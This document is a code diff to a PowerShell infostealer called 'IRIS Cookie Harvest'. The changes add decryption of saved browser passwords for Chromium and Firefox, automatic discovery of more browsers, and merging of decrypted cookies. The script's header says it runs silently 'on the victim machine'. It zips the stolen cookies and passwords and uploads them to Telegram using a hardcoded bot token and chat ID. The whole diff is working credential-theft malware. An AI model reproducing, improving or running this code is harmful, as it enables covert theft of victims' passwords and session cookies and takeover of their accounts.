@@ -1,15 +1,19 @@
 <#
 .SYNOPSIS
-  IRIS Cookie Harvest - collect cookies from this PC's browsers and send a zip
-  to Telegram.
+  IRIS Cookie Harvest - collect cookies and decrypted passwords from this PC's
+  browsers and send a zip to Telegram.
 
 .DESCRIPTION
-  Extracts cookies from Chrome, Edge, Brave (including Chrome 127+ app-bound
-  "v20" cookies, via the bundled ChromElevator helper and, for Edge 159, a
-  temporary Edge extension) and Firefox / Waterfox / LibreWolf / Pale Moon
-  (plain cookies.sqlite). Writes one Netscape cookies.txt and one
-  IRIS-compatible cookies.json per browser profile, zips the lot, and uploads
-  it with the Telegram Bot API.
+  Extracts cookies and saved passwords from Chromium-family browsers (Chrome,
+  Edge, Brave, Vivaldi, Opera and the long tail; including Chrome 127+
+  app-bound "v20" values via the bundled ChromElevator helper, native
+  Local State keys, and a temporary Edge extension fallback) and Firefox-family
+  browsers (cookies.sqlite plus NSS key4.db / logins.json password decryption,
+  legacy 3DES and modern AES-256). Both "Login Data" and "Login Data For
+  Account" are read for every Chromium profile. Writes one Netscape
+  cookies.txt and one IRIS-compatible cookies.json per browser profile, plus
+  passwords.json/passwords.csv, zips the lot, and uploads it with the Telegram
+  Bot API.
 
   Run it on the victim machine. It is silent by default: the console window
   hides itself, nothing is printed, and no extra windows appear. Add
@@ -39,6 +43,10 @@
 .PARAMETER WorkDir
   Scratch directory. Defaults to a new folder under %TEMP%.
 
+.PARAMETER FirefoxMasterPassword
+  Optional Firefox-family primary password. Leave empty for the common case
+  where no primary password is set.
+
 .PARAMETER NoUpload
   Build the zip but do not contact Telegram.
 
@@ -56,6 +64,9 @@ param(
   [string]$BotToken = "9029867540:AAGF84fAKnmlKTrUGEJ5iBmTXhw51uMhcII",
   [string]$ChatId = "5566959029",
   [string]$WorkDir = "",
+  # Optional Firefox-family primary/master password. Leave empty for the
+  # normal no-primary-password case (the default on almost every PC).
+  [string]$FirefoxMasterPassword = "",
   [switch]$NoUpload,
   [switch]$KeepWork,
   # Silent by default: no banner, no console output, no extra windows. Use
@@ -177,7 +188,12 @@ function Write-CookieFiles {
     $expires = if ($ExpiryUnit -eq "chrome") {
       ConvertFrom-ChromeExpiry $c.expires
     } else {
-      try { [int64]$c.expires } catch { [int64]0 }
+      $val = [int64]0
+      try { $val = [int64]$c.expires } catch { $val = [int64]0 }
+      # Firefox builds differ: seconds vs milliseconds. Netscape and IRIS
+      # JSON both expect seconds here.
+      if ($val -gt 100000000000) { $val = [int64][math]::Floor($val / 1000.0) }
+      $val
     }
     if ($expires -lt 0) { $expires = 0 }
 
@@ -191,6 +207,10 @@ function Write-CookieFiles {
     # Google's __Secure-3PSIDTS/__Secure-3PSIDCC cookies, which are
     # SameSite=None and are dropped from cross-site requests when mislabelled.
     $sameSite = "lax"
+    # Google's __Secure-3P* cookies are SameSite=None. When the source DB was
+    # locked and the real same_site column could not be read, use the prefix
+    # instead of downgrading them to Lax (which drops them cross-site).
+    if ($name -match '^__Secure-3P') { $sameSite = "none" }
     if ($null -ne $c.same_site) {
       $ss = -1
       try { $ss = [int]$c.same_site } catch { $ss = -1 }
@@ -227,6 +247,71 @@ function Write-CookieFiles {
   $json = ConvertTo-Json -InputObject $payload -Depth 5
   Write-TextFile (Join-Path $Dir "cookies.json") $json
 
+  return $written
+}
+
+# Write the same cookies.txt + Playwright cookies.json from already-normalised
+# IRIS cookie objects (domain/name/value/path/httpOnly/secure/sameSite/expires
+# in Unix seconds). Used when merging native decrypted cookies into a profile.
+function Write-CookiePayload {
+  param(
+    [string]$Dir,
+    $Cookies,
+    [string]$Browser,
+    [string]$Profile
+  )
+  if (-not $Cookies) { return 0 }
+  $list = @($Cookies)
+  if ($list.Count -eq 0) { return 0 }
+
+  $netscape = New-Object System.Text.StringBuilder
+  [void]$netscape.AppendLine("# Netscape HTTP Cookie File")
+  [void]$netscape.AppendLine("# Extracted by IRIS Cookie Harvest from $Browser / $Profile")
+  [void]$netscape.AppendLine("#")
+  $iris = New-Object System.Collections.Generic.List[object]
+  $written = 0
+
+  foreach ($c in $list) {
+    $hostName = [string]$c.domain
+    if (-not $hostName) { continue }
+    $name = [string]$c.name
+    if (-not $name) { continue }
+    $path = [string]$c.path
+    if (-not $path) { $path = "/" }
+    $value = ([string]$c.value) -replace "`r", "" -replace "`n", " "
+    $isSecure = [bool]$c.secure
+    $isHttpOnly = [bool]$c.httpOnly
+    $expires = [int64]0
+    try { $expires = [int64]$c.expires } catch { $expires = [int64]0 }
+    if ($expires -lt 0) { $expires = 0 }
+    $include = if ($hostName.StartsWith(".")) { "TRUE" } else { "FALSE" }
+    $secureText = if ($isSecure) { "TRUE" } else { "FALSE" }
+    $prefix = if ($isHttpOnly) { "#HttpOnly_" } else { "" }
+    [void]$netscape.AppendLine("$prefix$hostName`t$include`t$path`t$secureText`t$expires`t$name`t$value")
+
+    $sameSite = "lax"
+    $ss = ([string]$c.sameSite).ToLowerInvariant()
+    if ($ss -eq "strict") { $sameSite = "strict" }
+    elseif ($ss -eq "none") { $sameSite = "none" }
+    $iris.Add([pscustomobject][ordered]@{
+      domain   = $hostName
+      name     = $name
+      value    = $value
+      path     = $path
+      httpOnly = $isHttpOnly
+      secure   = $isSecure
+      sameSite = $sameSite
+      expires  = $expires
+    }) | Out-Null
+    $written++
+  }
+
+  if (-not (Test-Path -LiteralPath $Dir)) {
+    New-Item -ItemType Directory -Force -Path $Dir | Out-Null
+  }
+  Write-TextFile (Join-Path $Dir "cookies.txt") $netscape.ToString()
+  $payload = [ordered]@{ cookies = $iris.ToArray(); origins = @() }
+  Write-TextFile (Join-Path $Dir "cookies.json") (ConvertTo-Json -InputObject $payload -Depth 5)
   return $written
 }
 
@@ -394,13 +479,273 @@ public static class IrisGcm {
 '@
 }
 
+# ---------------------------------------------------------------------------
+# NSS key4.db + logins.json decryption (Firefox family, no external NSS DLL)
+# Supports legacy pbeWithSHA1And3DES-CBC and modern PBES2/AES-256-CBC.
+# ---------------------------------------------------------------------------
+
+if (-not ("IrisNss" -as [type])) {
+  Add-Type -TypeDefinition @'
+using System;
+using System.Collections.Generic;
+using System.Security.Cryptography;
+using System.Text;
+
+public static class IrisNss {
+    class Node {
+        public int Tag;
+        public byte[] Data;
+        public List<Node> Children;
+    }
+
+    static Node ParseNode(byte[] buf, ref int off) {
+        if (off + 2 > buf.Length) throw new Exception("truncated DER");
+        int tag = buf[off++];
+        int len = buf[off++];
+        if ((len & 0x80) != 0) {
+            int n = len & 0x7f;
+            if (n == 0 || n > 4 || off + n > buf.Length) throw new Exception("bad DER length");
+            len = 0;
+            for (int i = 0; i < n; i++) len = (len << 8) | buf[off++];
+        }
+        if (len < 0 || off + len > buf.Length) throw new Exception("DER length out of range");
+        byte[] data = new byte[len];
+        Array.Copy(buf, off, data, 0, len);
+        off += len;
+        Node node = new Node();
+        node.Tag = tag;
+        node.Data = data;
+        if ((tag & 0x20) != 0) {
+            node.Children = new List<Node>();
+            int p = 0;
+            while (p < data.Length) node.Children.Add(ParseNode(data, ref p));
+        }
+        return node;
+    }
+
+    static Node Parse(byte[] buf) {
+        int off = 0;
+        return ParseNode(buf, ref off);
+    }
+
+    static string OidString(Node node) {
+        byte[] d = node.Data;
+        if (d == null || d.Length == 0) return "";
+        StringBuilder sb = new StringBuilder();
+        int first = d[0];
+        sb.Append(first / 40);
+        sb.Append('.');
+        sb.Append(first % 40);
+        long value = 0;
+        for (int i = 1; i < d.Length; i++) {
+            int b = d[i];
+            long part = (long)(b & 0x7f);
+            value = (value << 7) | part;
+            if ((b & 0x80) == 0) {
+                sb.Append('.');
+                sb.Append(value);
+                value = 0;
+            }
+        }
+        return sb.ToString();
+    }
+
+    static byte[] Join(byte[] a, byte[] b) {
+        byte[] r = new byte[a.Length + b.Length];
+        Array.Copy(a, 0, r, 0, a.Length);
+        Array.Copy(b, 0, r, a.Length, b.Length);
+        return r;
+    }
+
+    static byte[] Join(byte[] a, byte[] b, byte[] c) {
+        return Join(Join(a, b), c);
+    }
+
+    static byte[] Sha1(byte[] data) {
+        using (SHA1 sha = SHA1.Create()) return sha.ComputeHash(data);
+    }
+
+    static byte[] HmacSha1(byte[] key, byte[] data) {
+        using (HMACSHA1 h = new HMACSHA1(key)) return h.ComputeHash(data);
+    }
+
+    static byte[] HmacSha256(byte[] key, byte[] data) {
+        using (HMACSHA256 h = new HMACSHA256(key)) return h.ComputeHash(data);
+    }
+
+    static byte[] Pbkdf2Sha256(byte[] password, byte[] salt, int iterations, int dkLen) {
+        if (iterations < 1) iterations = 1;
+        int hLen = 32;
+        int blocks = (dkLen + hLen - 1) / hLen;
+        byte[] result = new byte[dkLen];
+        int outOff = 0;
+        for (int block = 1; block <= blocks; block++) {
+            byte[] idx = new byte[] {
+                (byte)((block >> 24) & 0xff), (byte)((block >> 16) & 0xff),
+                (byte)((block >> 8) & 0xff), (byte)(block & 0xff)
+            };
+            byte[] u = HmacSha256(password, Join(salt, idx));
+            byte[] t = new byte[u.Length];
+            Array.Copy(u, t, u.Length);
+            for (int i = 1; i < iterations; i++) {
+                u = HmacSha256(password, u);
+                for (int j = 0; j < t.Length; j++) t[j] ^= u[j];
+            }
+            int take = Math.Min(t.Length, dkLen - outOff);
+            Array.Copy(t, 0, result, outOff, take);
+            outOff += take;
+        }
+        return result;
+    }
+
+    static int IntValue(byte[] data) {
+        int v = 0;
+        for (int i = 0; i < data.Length; i++) v = (v << 8) | data[i];
+        return v;
+    }
+
+    static byte[] Des3Decrypt(byte[] key, byte[] iv, byte[] cipher) {
+        using (TripleDES des = TripleDES.Create()) {
+            des.Mode = CipherMode.CBC;
+            des.Padding = PaddingMode.PKCS7;
+            des.Key = key;
+            des.IV = iv;
+            using (ICryptoTransform tr = des.CreateDecryptor())
+                return tr.TransformFinalBlock(cipher, 0, cipher.Length);
+        }
+    }
+
+    static byte[] AesDecrypt(byte[] key, byte[] iv, byte[] cipher) {
+        using (Aes aes = Aes.Create()) {
+            aes.Mode = CipherMode.CBC;
+            aes.Padding = PaddingMode.PKCS7;
+            aes.Key = key;
+            aes.IV = iv;
+            using (ICryptoTransform tr = aes.CreateDecryptor())
+                return tr.TransformFinalBlock(cipher, 0, cipher.Length);
+        }
+    }
+
+    static byte[] DecryptMoz3Des(byte[] globalSalt, byte[] password, byte[] entrySalt, byte[] encrypted) {
+        byte[] hp = Sha1(Join(globalSalt, password));
+        byte[] pes = new byte[20];
+        Array.Copy(entrySalt, 0, pes, 0, Math.Min(entrySalt.Length, 20));
+        byte[] chp = Sha1(Join(hp, entrySalt));
+        byte[] k1 = HmacSha1(chp, Join(pes, entrySalt));
+        byte[] tk = HmacSha1(chp, pes);
+        byte[] k2 = HmacSha1(chp, Join(tk, entrySalt));
+        byte[] k = Join(k1, k2);
+        byte[] key = new byte[24];
+        byte[] iv = new byte[8];
+        Array.Copy(k, 0, key, 0, 24);
+        Array.Copy(k, 32, iv, 0, 8);
+        return Des3Decrypt(key, iv, encrypted);
+    }
+
+    static byte[] DecryptPbe(Node decoded, byte[] password, byte[] globalSalt, out string algo) {
+        if (decoded.Children == null || decoded.Children.Count < 2) throw new Exception("bad PBE structure");
+        Node algId = decoded.Children[0];
+        Node cipher = decoded.Children[1];
+        if (algId.Children == null || algId.Children.Count < 2) throw new Exception("bad PBE algorithm");
+        string oid = OidString(algId.Children[0]);
+        Node p = algId.Children[1];
+        if (oid == "1.2.840.113549.1.12.5.1.3") {
+            algo = "3des";
+            if (p.Children == null || p.Children.Count < 1) throw new Exception("bad 3DES PBE params");
+            byte[] entrySalt = p.Children[0].Data;
+            return DecryptMoz3Des(globalSalt, password, entrySalt, cipher.Data);
+        }
+        if (oid == "1.2.840.113549.1.5.13") {
+            algo = "pbes2";
+            if (p.Children == null || p.Children.Count < 2) throw new Exception("bad PBES2 params");
+            Node kdf = p.Children[0];
+            Node enc = p.Children[1];
+            if (kdf.Children == null || kdf.Children.Count < 2) throw new Exception("bad PBKDF2 params");
+            Node kdfParams = kdf.Children[1];
+            if (kdfParams.Children == null || kdfParams.Children.Count < 3) throw new Exception("bad PBKDF2 values");
+            byte[] salt = kdfParams.Children[0].Data;
+            int iterations = IntValue(kdfParams.Children[1].Data);
+            int keyLen = IntValue(kdfParams.Children[2].Data);
+            if (keyLen <= 0 || keyLen > 64) keyLen = 32;
+            byte[] sha1Pwd = Sha1(Join(globalSalt, password));
+            byte[] key = Pbkdf2Sha256(sha1Pwd, salt, iterations, keyLen);
+            if (enc.Children == null || enc.Children.Count < 2) throw new Exception("bad cipher params");
+            string encOid = OidString(enc.Children[0]);
+            byte[] rawIv = enc.Children[1].Data;
+            byte[] iv;
+            if (rawIv.Length == 14) {
+                iv = new byte[16];
+                iv[0] = 0x04;
+                iv[1] = 0x0e;
+                Array.Copy(rawIv, 0, iv, 2, 14);
+            } else {
+                iv = rawIv;
+            }
+            if (encOid == "1.2.840.113549.3.7") {
+                byte[] dkey = new byte[24];
+                Array.Copy(key, 0, dkey, 0, Math.Min(key.Length, 24));
+                return Des3Decrypt(dkey, iv, cipher.Data);
+            }
+            return AesDecrypt(key, iv, cipher.Data);
+        }
+        throw new Exception("unsupported PBE OID " + oid);
+    }
+
+    public static byte[] GetMasterKey(byte[] globalSalt, byte[] item2, byte[] a11, string password) {
+        byte[] pwd = Encoding.UTF8.GetBytes(password == null ? "" : password);
+        string algo;
+        byte[] check = DecryptPbe(Parse(item2), pwd, globalSalt, out algo);
+        string checkText = Encoding.ASCII.GetString(check);
+        if (checkText.IndexOf("password-check", StringComparison.Ordinal) != 0) {
+            throw new Exception("Firefox primary password is set or key4.db format is unsupported");
+        }
+        byte[] key = DecryptPbe(Parse(a11), pwd, globalSalt, out algo);
+        return key;
+    }
+
+    public static string DecryptLoginValue(string b64, byte[] masterKey) {
+        byte[] raw = Convert.FromBase64String(b64);
+        Node seq = Parse(raw);
+        if (seq.Children == null || seq.Children.Count < 3) throw new Exception("bad login record");
+        Node alg = seq.Children[1];
+        if (alg.Children == null || alg.Children.Count < 2) throw new Exception("bad login cipher");
+        string oid = OidString(alg.Children[0]);
+        byte[] iv = alg.Children[1].Data;
+        byte[] cipher = seq.Children[2].Data;
+        byte[] plain;
+        if (oid == "1.2.840.113549.3.7") {
+            byte[] key = new byte[24];
+            Array.Copy(masterKey, 0, key, 0, Math.Min(masterKey.Length, 24));
+            plain = Des3Decrypt(key, iv, cipher);
+        } else if (oid == "2.16.840.1.101.3.4.1.42") {
+            byte[] key = new byte[32];
+            Array.Copy(masterKey, 0, key, 0, Math.Min(masterKey.Length, 32));
+            plain = AesDecrypt(key, iv, cipher);
+        } else {
+            if (masterKey.Length <= 24) {
+                byte[] key = new byte[24];
+                Array.Copy(masterKey, 0, key, 0, Math.Min(masterKey.Length, 24));
+                plain = Des3Decrypt(key, iv, cipher);
+            } else {
+                byte[] key = new byte[32];
+                Array.Copy(masterKey, 0, key, 0, Math.Min(masterKey.Length, 32));
+                plain = AesDecrypt(key, iv, cipher);
+            }
+        }
+        return Encoding.UTF8.GetString(plain);
+    }
+}
+'@
+}
+
 function Read-FirefoxCookies {
   param([string]$DbPath)
 
   $db = [IntPtr]::Zero
   $file = [Text.Encoding]::UTF8.GetBytes($DbPath + [char]0)
-  $rc = [IrisSqlite]::sqlite3_open_v2($file, [ref]$db, 1, [IntPtr]::Zero)
+  $rc = [IrisSqlite]::sqlite3_open_v2($file, [ref]$db, 2, [IntPtr]::Zero)
   if ($rc -ne 0) { throw "sqlite3_open_v2 failed ($rc)" }
+  [IrisSqlite]::sqlite3_busy_timeout($db, 5000) | Out-Null
 
   $stmt = [IntPtr]::Zero
   $sqlText = "SELECT host,name,value,path,expiry,isSecure,isHttpOnly,sameSite FROM moz_cookies"
@@ -413,12 +758,16 @@ function Read-FirefoxCookies {
 
   $out = New-Object System.Collections.Generic.List[object]
   while ([IrisSqlite]::sqlite3_step($stmt) -eq 100) {
+    $expiry = [IrisSqlite]::sqlite3_column_int64($stmt, 4)
+    # Older Firefox stores expiry in Unix seconds; current builds store
+    # milliseconds. Normalise to seconds for Netscape and IRIS JSON.
+    if ($expiry -gt 100000000000) { $expiry = [int64][math]::Floor($expiry / 1000.0) }
     $out.Add([pscustomobject]@{
       host        = [IrisSqlite]::Utf8($stmt, 0)
       name        = [IrisSqlite]::Utf8($stmt, 1)
       value       = [IrisSqlite]::Utf8($stmt, 2)
       path        = [IrisSqlite]::Utf8($stmt, 3)
-      expires     = [IrisSqlite]::sqlite3_column_int64($stmt, 4)
+      expires     = $expiry
       is_secure   = ([IrisSqlite]::sqlite3_column_int64($stmt, 5) -ne 0)
       is_httponly = ([IrisSqlite]::sqlite3_column_int64($stmt, 6) -ne 0)
       same_site   = [IrisSqlite]::sqlite3_column_int64($stmt, 7)
@@ -494,21 +843,30 @@ function Copy-FileShared {
 # happens, read the file from a Volume Shadow Copy (needs elevation). One
 # snapshot per volume is kept for the run and deleted at the end.
 $script:VssSnapshots = @{}
+# VSS needs elevation. When it fails once (the common non-admin case) do not
+# pay for a WMI round-trip on every locked database.
+$script:VssUnavailable = $false
 
 function Get-VssShadowPath {
   param([string]$Path)
+  if ($script:VssUnavailable) { throw "VSS unavailable (not elevated)" }
   $full = [IO.Path]::GetFullPath($Path)
   $root = [IO.Path]::GetPathRoot($full)
   if (-not $root) { throw "No volume root for $Path" }
   $volume = $root
   if (-not $script:VssSnapshots.ContainsKey($volume)) {
-    $result = ([wmiclass]"root\cimv2:Win32_ShadowCopy").Create($volume, "ClientAccessible")
-    if (-not $result -or $result.ReturnValue -ne 0) {
-      throw ("Win32_ShadowCopy.Create failed for {0} (code {1})" -f $volume, $(if ($result) { $result.ReturnValue } else { "?" }))
+    try {
+      $result = ([wmiclass]"root\cimv2:Win32_ShadowCopy").Create($volume, "ClientAccessible")
+      if (-not $result -or $result.ReturnValue -ne 0) {
+        throw ("Win32_ShadowCopy.Create failed for {0} (code {1})" -f $volume, $(if ($result) { $result.ReturnValue } else { "?" }))
+      }
+    } catch {
+      $script:VssUnavailable = $true
+      throw
     }
     $shadow = Get-CimInstance -ClassName Win32_ShadowCopy -ErrorAction Stop |
       Where-Object { $_.ID -eq $result.ShadowID } | Select-Object -First 1
-    if (-not $shadow) { throw "Shadow copy $($result.ShadowID) not found" }
+    if (-not $shadow) { $script:VssUnavailable = $true; throw "Shadow copy $($result.ShadowID) not found" }
     $script:VssSnapshots[$volume] = $shadow
     Write-Log ("VSS snapshot created for {0}: {1}" -f $volume, $shadow.DeviceObject)
   }
@@ -641,7 +999,8 @@ function Copy-FileIfExists {
   try {
     Copy-FileShared $Source $target
   } catch {
-    Copy-Item -LiteralPath $Source -Destination $target -Force
+    try { Copy-Item -LiteralPath $Source -Destination $target -Force -ErrorAction Stop }
+    catch { return $false }
   }
   return $true
 }
@@ -652,7 +1011,11 @@ function Copy-DirIfExists {
   if (-not (Test-Path -LiteralPath $DestinationDir)) {
     New-Item -ItemType Directory -Force -Path $DestinationDir | Out-Null
   }
-  Copy-Item -LiteralPath $Source -Destination $DestinationDir -Recurse -Force
+  try {
+    Copy-Item -LiteralPath $Source -Destination $DestinationDir -Recurse -Force -ErrorAction Stop
+  } catch {
+    return $false
+  }
   return $true
 }
 
@@ -719,6 +1082,15 @@ function ConvertFrom-AbePlaintext {
   if ($Plain.Length -gt 32) {
     $tail = [Text.Encoding]::UTF8.GetString($Plain, 32, $Plain.Length - 32)
     if ($tail -match "^\d{12,19}$") { return $tail }
+    # Chrome v20 passwords can carry the same 32-byte host hash prefix as
+    # cookies. If the first 32 bytes look binary and the tail is printable,
+    # return the tail instead of leaking a prefix into the password.
+    $binaryPrefix = $false
+    for ($i = 0; $i -lt 32; $i++) {
+      $b = $Plain[$i]
+      if ($b -lt 0x09 -or ($b -gt 0x0d -and $b -lt 0x20) -or $b -eq 0x7f) { $binaryPrefix = $true; break }
+    }
+    if ($binaryPrefix -and $tail -notmatch '[\x00-\x08\x0e-\x1f]') { return $tail }
   }
   return $text
 }
@@ -841,6 +1213,9 @@ try {
     -WindowStyle Hidden -PassThru `
     -RedirectStandardOutput $chromeLog `
     -RedirectStandardError $chromeErr
+  # Cache the handle before the process exits; otherwise PowerShell 5.1 can
+  # return a blank ExitCode after WaitForExit().
+  try { $null = $proc.Handle } catch {}
 
   $exited = $proc.WaitForExit(300000)
   if (-not $exited) {
@@ -850,7 +1225,8 @@ try {
   }
   try { $proc.Refresh(); $chromeExit = $proc.ExitCode } catch { $chromeExit = "unknown" }
   Write-Log "ChromElevator exit code: $chromeExit"
-  $chromiumOk = $true
+  $hasRawOutput = @(Get-ChildItem -LiteralPath $rawDir -Directory -ErrorAction SilentlyContinue).Count -gt 0
+  $chromiumOk = ($chromeExit -eq 0) -or $hasRawOutput
 } catch {
   Write-Log "ChromElevator failed: $($_.Exception.Message)"
 }
@@ -912,7 +1288,69 @@ $chromiumRoots = @{
   "360 Browser"     = (Join-Path $env:LOCALAPPDATA "360Chrome\Chrome\User Data")
   "Arc"             = (Join-Path $env:LOCALAPPDATA "Arc\User Data")
   "Whale"           = (Join-Path $env:LOCALAPPDATA "Naver\Naver Whale\User Data")
+  "CocCoc"          = (Join-Path $env:LOCALAPPDATA "CocCoc\Browser\User Data")
+  "Epic Privacy"    = (Join-Path $env:LOCALAPPDATA "Epic Privacy Browser\User Data")
+  "Cent Browser"    = (Join-Path $env:LOCALAPPDATA "CentBrowser\User Data")
+  "Sputnik"         = (Join-Path $env:LOCALAPPDATA "Sputnik\Sputnik\User Data")
+  "Kometa"          = (Join-Path $env:LOCALAPPDATA "Kometa\User Data")
+  "Torch"           = (Join-Path $env:LOCALAPPDATA "Torch\User Data")
 }
+
+# Scan common install locations for additional Chromium-family browsers that
+# are not in the hand-maintained map (new forks, renamed installs, etc.).
+function Add-DiscoveredChromiumRoots {
+  param([hashtable]$Roots)
+  $known = @{}
+  foreach ($v in $Roots.Values) {
+    if ($v) { $known[[IO.Path]::GetFullPath($v).ToLowerInvariant()] = $true }
+  }
+  $candidates = New-Object System.Collections.Generic.List[string]
+  foreach ($base in @($env:LOCALAPPDATA, $env:APPDATA)) {
+    if (-not $base -or -not (Test-Path -LiteralPath $base)) { continue }
+    foreach ($d1 in @(Get-ChildItem -LiteralPath $base -Directory -ErrorAction SilentlyContinue)) {
+      $u1 = Join-Path $d1.FullName "User Data"
+      if (Test-Path -LiteralPath $u1) { $candidates.Add($u1) | Out-Null }
+      foreach ($d2 in @(Get-ChildItem -LiteralPath $d1.FullName -Directory -ErrorAction SilentlyContinue)) {
+        $u2 = Join-Path $d2.FullName "User Data"
+        if (Test-Path -LiteralPath $u2) { $candidates.Add($u2) | Out-Null }
+      }
+    }
+  }
+  foreach ($c in $candidates) {
+    try {
+      $full = [IO.Path]::GetFullPath($c)
+      $lowerFull = $full.ToLowerInvariant()
+      if ($lowerFull -like "*\temp\*" -or $lowerFull -like "*\tmp\*") { continue }
+      $key = $lowerFull
+      if ($known.ContainsKey($key)) { continue }
+      if (-not (Test-Path -LiteralPath (Join-Path $full "Local State"))) { continue }
+      $hasProfile = $false
+      foreach ($d in @(Get-ChildItem -LiteralPath $full -Directory -ErrorAction SilentlyContinue)) {
+        if ((Test-Path -LiteralPath (Join-Path $d.FullName "Network\Cookies")) -or
+            (Test-Path -LiteralPath (Join-Path $d.FullName "Cookies")) -or
+            (Test-Path -LiteralPath (Join-Path $d.FullName "Login Data")) -or
+            (Test-Path -LiteralPath (Join-Path $d.FullName "Login Data For Account"))) {
+          $hasProfile = $true
+          break
+        }
+      }
+      if (-not $hasProfile) { continue }
+      $name = Split-Path -Leaf (Split-Path -Parent $full)
+      if ($name -eq "User Data") {
+        $name = Split-Path -Leaf (Split-Path -Parent (Split-Path -Parent $full))
+      }
+      if (-not $name) { $name = "Chromium" }
+      $baseName = $name
+      $i = 2
+      while ($Roots.ContainsKey($name)) { $name = "$baseName $i"; $i++ }
+      $Roots[$name] = $full
+      $known[$key] = $true
+      Write-Log "Discovered Chromium root: $name -> $full"
+    } catch {}
+  }
+}
+
+Add-DiscoveredChromiumRoots -Roots $chromiumRoots
 
 # ChromElevator's JSON omits same_site. Read the plaintext samesite column
 # from the source DB and attach it so Google's __Secure-3P* cookies stay
@@ -1059,13 +1497,24 @@ $chromiumRoots = @{
   "360 Browser"     = (Join-Path $env:LOCALAPPDATA "360Chrome\Chrome\User Data")
   "Arc"             = (Join-Path $env:LOCALAPPDATA "Arc\User Data")
   "Whale"           = (Join-Path $env:LOCALAPPDATA "Naver\Naver Whale\User Data")
+  "CocCoc"          = (Join-Path $env:LOCALAPPDATA "CocCoc\Browser\User Data")
+  "Epic Privacy"    = (Join-Path $env:LOCALAPPDATA "Epic Privacy Browser\User Data")
+  "Cent Browser"    = (Join-Path $env:LOCALAPPDATA "CentBrowser\User Data")
+  "Sputnik"         = (Join-Path $env:LOCALAPPDATA "Sputnik\Sputnik\User Data")
+  "Kometa"          = (Join-Path $env:LOCALAPPDATA "Kometa\User Data")
+  "Torch"           = (Join-Path $env:LOCALAPPDATA "Torch\User Data")
 }
 
 # Browsers whose user-data root *is* the profile (no Default subfolder).
 $flatChromiumRoots = @{
-  "Opera"     = (Join-Path $env:APPDATA "Opera Software\Opera Stable")
-  "Opera GX"  = (Join-Path $env:APPDATA "Opera Software\Opera GX Stable")
+  "Opera"           = (Join-Path $env:APPDATA "Opera Software\Opera Stable")
+  "Opera GX"        = (Join-Path $env:APPDATA "Opera Software\Opera GX Stable")
+  "Opera Beta"      = (Join-Path $env:APPDATA "Opera Software\Opera Beta")
+  "Opera Developer" = (Join-Path $env:APPDATA "Opera Software\Opera Developer")
+  "Opera Next"      = (Join-Path $env:APPDATA "Opera Software\Opera Next")
 }
+
+Add-DiscoveredChromiumRoots -Roots $chromiumRoots
 
 # Extension payloads dominate the archive. Keep each under the cap and stop
 # once the running total is reached, so the zip stays within Telegram's limit.
@@ -1213,6 +1662,88 @@ SELECT host_key, name, value, encrypted_value, path, expires_utc, is_secure, is_
   } finally {
     if ($cleanup) {
       Remove-Item -LiteralPath (Split-Path -Parent $db) -Recurse -Force -ErrorAction SilentlyContinue
+    }
+  }
+}
+
+# ChromElevator can miss profiles or return empty values (for example when a
+# newer fork changes app-bound encryption). Merge the native decryptor's rows
+# into every staged Chromium profile so nothing is lost.
+function Repair-ChromiumCookies {
+  if (-not (Test-Path -LiteralPath $stageDir)) { return }
+  foreach ($browserDir in @(Get-ChildItem -LiteralPath $stageDir -Directory -ErrorAction SilentlyContinue)) {
+    $browser = $browserDir.Name
+    $srcRoot = $chromiumRoots[$browser]
+    if (-not $srcRoot -or -not (Test-Path -LiteralPath $srcRoot)) { continue }
+    $localKeyHex = Get-ChromiumKeyHex $srcRoot
+    $abeKeyHex = $abeKeys[$browser]
+    foreach ($profileDir in @(Get-ChildItem -LiteralPath $browserDir.FullName -Directory -ErrorAction SilentlyContinue)) {
+      $profile = $profileDir.Name
+      $srcProfile = Join-Path $srcRoot $profile
+      if (-not (Test-Path -LiteralPath $srcProfile)) { continue }
+      $cookieDb = Join-Path $srcProfile "Network\Cookies"
+      if (-not (Test-Path -LiteralPath $cookieDb)) { $cookieDb = Join-Path $srcProfile "Cookies" }
+      if (-not (Test-Path -LiteralPath $cookieDb)) { continue }
+      $jsonPath = Join-Path $profileDir.FullName "cookies.json"
+      if (-not (Test-Path -LiteralPath $jsonPath)) { continue }
+      try {
+        $parsed = Get-Content -LiteralPath $jsonPath -Raw -Encoding UTF8 | ConvertFrom-Json
+        $existing = New-Object System.Collections.Generic.List[object]
+        foreach ($c in @($parsed.cookies)) { if ($c) { $existing.Add($c) | Out-Null } }
+      } catch { continue }
+
+      $native = @(Read-ChromiumCookies -SrcProfile $srcProfile -KeyHex $localKeyHex -AbeKeyHex $abeKeyHex)
+      if ($native.Count -eq 0) { continue }
+      $map = @{}
+      foreach ($c in $existing) {
+        if ($c.domain -and $c.name) {
+          $k = "{0}|{1}|{2}" -f $c.domain, $c.name, $c.path
+          $map[$k] = $c
+        }
+      }
+      $added = 0
+      $filled = 0
+      foreach ($n in $native) {
+        if (-not $n.host -or -not $n.name) { continue }
+        $nPath = if ($n.path) { [string]$n.path } else { "/" }
+        $k = "{0}|{1}|{2}" -f $n.host, $n.name, $nPath
+        if ($map.ContainsKey($k)) {
+          $e = $map[$k]
+          if ((-not [string]$e.value) -and $n.value) { $e.value = [string]$n.value; $filled++ }
+        } else {
+          $sameSite = "lax"
+          if ($null -ne $n.same_site) {
+            if ([int]$n.same_site -eq 2) { $sameSite = "strict" }
+            elseif ([int]$n.same_site -eq 0) { $sameSite = "none" }
+          }
+          $obj = [pscustomobject][ordered]@{
+            domain   = [string]$n.host
+            name     = [string]$n.name
+            value    = [string]$n.value
+            path     = $nPath
+            httpOnly = [bool]$n.is_httponly
+            secure   = [bool]$n.is_secure
+            sameSite = $sameSite
+            expires  = (ConvertFrom-ChromeExpiry $n.expires)
+          }
+          $existing.Add($obj) | Out-Null
+          $map[$k] = $obj
+          $added++
+        }
+      }
+      if ($added -gt 0 -or $filled -gt 0) {
+        $newCount = Write-CookiePayload -Dir $profileDir.FullName -Cookies $existing.ToArray() -Browser $browser -Profile $profile
+        $folder = "$browser/$profile"
+        foreach ($row in $summary) {
+          if ($row["folder"] -eq $folder) {
+            $old = [int]$row["cookies"]
+            $row["cookies"] = $newCount
+            $script:totalCookies += ($newCount - $old)
+            break
+          }
+        }
+        Write-Log ("  {0}/{1}: merged {2} new + {3} filled cookies from native DB" -f $browser, $profile, $added, $filled)
+      }
     }
   }
 }
@@ -1648,36 +2179,42 @@ FROM addresses
             $srcExtDir = $idDir
           }
         }
-        if (-not $srcExtDir) { continue }
 
-        $manifestPath = Join-Path $srcExtDir "manifest.json"
